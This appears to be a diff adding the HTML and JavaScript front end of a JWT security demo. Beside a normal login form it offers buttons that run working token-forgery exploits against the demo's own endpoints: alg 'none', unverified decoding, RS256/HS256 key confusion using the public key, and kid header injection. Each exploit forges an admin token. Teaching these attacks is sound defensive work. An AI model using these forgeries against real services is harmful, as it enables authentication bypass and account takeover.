@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background-color: #f5f5f5;
+        }
+        .login-container {
+            background: white;
+            padding: 2rem;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            min-width: fit-content;
+            width: 60%;
+        }
+        h1 {
+            text-align: center;
+            color: #333;
+        }
+        .form-group {
+            margin-bottom: 1rem;
+        }
+        label {
+            display: block;
+            margin-bottom: 0.5rem;
+            color: #555;
+        }
+        input {
+            width: 100%;
+            padding: 0.5rem;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+        }
+        button {
+            width: 100%;
+            margin-top: 0.5rem;
+            padding: 0.75rem;
+            background-color: #007bff;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-size: 1rem;
+        }
+        button:hover {
+            background-color: #0056b3;
+        }
+        #examples div {
+            display: flex;
+            gap: 0.5rem;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <h1>Login</h1>
+        <form id="login-form">
+            <div class="form-group">
+                <label for="username">Username:</label>
+                <input type="text" id="username" name="username" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Password:</label>
+                <input type="password" id="password" name="password" required>
+            </div>
+            <button type="submit">Login</button>
+        </form>
+        <div id="status" style="margin-top: 1rem; color: #555;"></div>
+        <div id="examples" style="margin-top: 1rem;">
+            <div>
+                <button onclick="noneHandler()">none</button>
+                <button onclick="noneExploitHandler()">none exploit</button>
+            </div>
+            <div>
+                <button onclick="decodeHandler()">decode</button>
+                <button onclick="decodeExploitHandler()">decode exploit</button>
+            </div>
+            <div>
+                <button onclick="confusionHandler()">confusion</button>
+                <button onclick="confusionExploitHandler()">confusion exploit</button>
+            </div>
+            <div>
+                <button onclick="kidHandler()">kid</button>
+                <button onclick="kidExploitHandler()">kid exploit</button>
+            </div>
+        </div>
+    </div>
+    <script>
+        sessionStorage.clear();
+        const form = document.getElementById('login-form');
+        const status = document.getElementById('status');
+
+        form.addEventListener('submit', async (event) => {
+            event.preventDefault();
+
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            try {
+                const response = await fetch('/jwt', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/x-www-form-urlencoded'
+                    },
+                    body: new URLSearchParams({ username, password })
+                });
+
+                if (!response.ok) {
+                    status.textContent = 'Invalid credentials';
+                    sessionStorage.removeItem("token");
+                    return;
+                }
+
+                const token = response.headers.get('Authorization') || (await response.json()).token;
+
+                if (!token) {
+                    status.textContent = 'Token missing from response';
+                    return;
+                }
+
+                sessionStorage.setItem('token', token);
+
+                const protectedResponse = await fetch('/protected', {
+                    headers: {
+                        Authorization: token
+                    }
+                });
+
+                const protectedText = await protectedResponse.text();
+                status.textContent = protectedText;
+            } catch (error) {
+                status.textContent = 'Login failed';
+            }
+        });
+
+        const noneHandler = async () => {
+            const token = sessionStorage.getItem("token");
+
+            if (token === null) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            const response = await fetch("/none", { headers: { Authorization: token } });
+            status.textContent = await response.text()
+        }
+
+        const noneExploitHandler = async () => {
+            const token = sessionStorage.getItem("token")?.slice(7);
+            
+            if (token === undefined) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            let [header, payload] = token.split(".");
+            header = JSON.parse(atob(header));
+            header["alg"] = "none";
+            header = btoa(JSON.stringify(header));
+            header = header.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+            payload = JSON.parse(atob(payload));
+            payload["username"] = "admin";
+            payload = btoa(JSON.stringify(payload));
+            payload = payload.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+
+            const response = await fetch("/none", {
+                headers: { Authorization: `Bearer ${header}.${payload}.` }
+            });
+
+            status.textContent = await response.text()
+        }
+
+        const decodeHandler = async () => {
+            const token = sessionStorage.getItem("token");
+
+            if (token === null) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            const response = await fetch("/decode", { headers: { Authorization: token } });
+            status.textContent = await response.text()
+        }
+
+        const decodeExploitHandler = async () => {
+            const token = sessionStorage.getItem("token")?.slice(7);
+
+            if (token === undefined) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            let [header, payload] = token.split(".");
+            payload = JSON.parse(atob(payload));
+            payload["username"] = "admin";
+            payload = btoa(JSON.stringify(payload));
+            payload = payload.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+
+            const response = await fetch("/decode", {
+                headers: { Authorization: `Bearer ${header}.${payload}.` }
+            });
+
+            status.textContent = await response.text()
+        }
+
+        const confusionHandler = async () => {
+            const token = sessionStorage.getItem("token");
+
+            if (token === null) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            const response = await fetch("/confusion", { headers: { Authorization: token } });
+            status.textContent = await response.text()
+        }
+
+        const confusionExploitHandler = async () => {
+            const token = sessionStorage.getItem("token")?.slice(7);
+
+            if (token === undefined) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            let [header, payload] = token.split(".");
+            header = JSON.parse(atob(header));
+            header["alg"] = "HS256";
+            header = btoa(JSON.stringify(header));
+            header = header.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+            payload = JSON.parse(atob(payload));
+            payload["username"] = "admin";
+            payload = btoa(JSON.stringify(payload));
+            payload = payload.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+
+            let binary = "";
+            new Uint8Array(await crypto.subtle.sign(
+                "HMAC",
+                await crypto.subtle.importKey(
+                    "raw",
+                    new TextEncoder().encode(await fetch("/public.pem", { method: "GET" }).then(r => r.text())),
+                    { name: "HMAC", hash: "SHA-256" },
+                    false,
+                    ["sign"]
+                ),
+                new TextEncoder().encode(`${header}.${payload}`)
+            )).forEach(b => binary += String.fromCharCode(b));
+            const signature = btoa(binary).replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+            
+            const response = await fetch("/confusion", {
+                headers: { Authorization: `Bearer ${header}.${payload}.${signature}` }
+            });
+
+            status.textContent = await response.text();
+        }
+
+        const kidHandler = async () => {
+            const token = sessionStorage.getItem("token");
+
+            if (token === null) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            const response = await fetch("/kid", { headers: { Authorization: token } });
+            status.textContent = await response.text()
+        }
+
+        const kidExploitHandler = async () => {
+            const token = sessionStorage.getItem("token")?.slice(7);
+
+            if (token === undefined) {
+                status.textContent = "You are not logged in!";
+                return;
+            }
+
+            let [header, payload] = token.split(".");
+            header = JSON.parse(atob(header));
+            header["alg"] = "HS256";
+            header["kid"] = "index.html";
+            header = btoa(JSON.stringify(header));
+            header = header.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+            payload = JSON.parse(atob(payload));
+            payload["username"] = "admin";
+            payload = btoa(JSON.stringify(payload));
+            payload = payload.replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+
+            let binary = "";
+            new Uint8Array(await crypto.subtle.sign(
+                "HMAC",
+                await crypto.subtle.importKey(
+                    "raw",
+                    new TextEncoder().encode(await fetch("/", { method: "GET" }).then(r => r.text())),
+                    { name: "HMAC", hash: "SHA-256" },
+                    false,
+                    ["sign"]
+                ),
+                new TextEncoder().encode(`${header}.${payload}`)
+            )).forEach(b => binary += String.fromCharCode(b));
+            const signature = btoa(binary).replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
+
+            const response = await fetch("/kid", {
+                headers: { Authorization: `Bearer ${header}.${payload}.${signature}` }
+            });
+
+            status.textContent = await response.text()
+        }
+    </script>
+</body>
+</html>
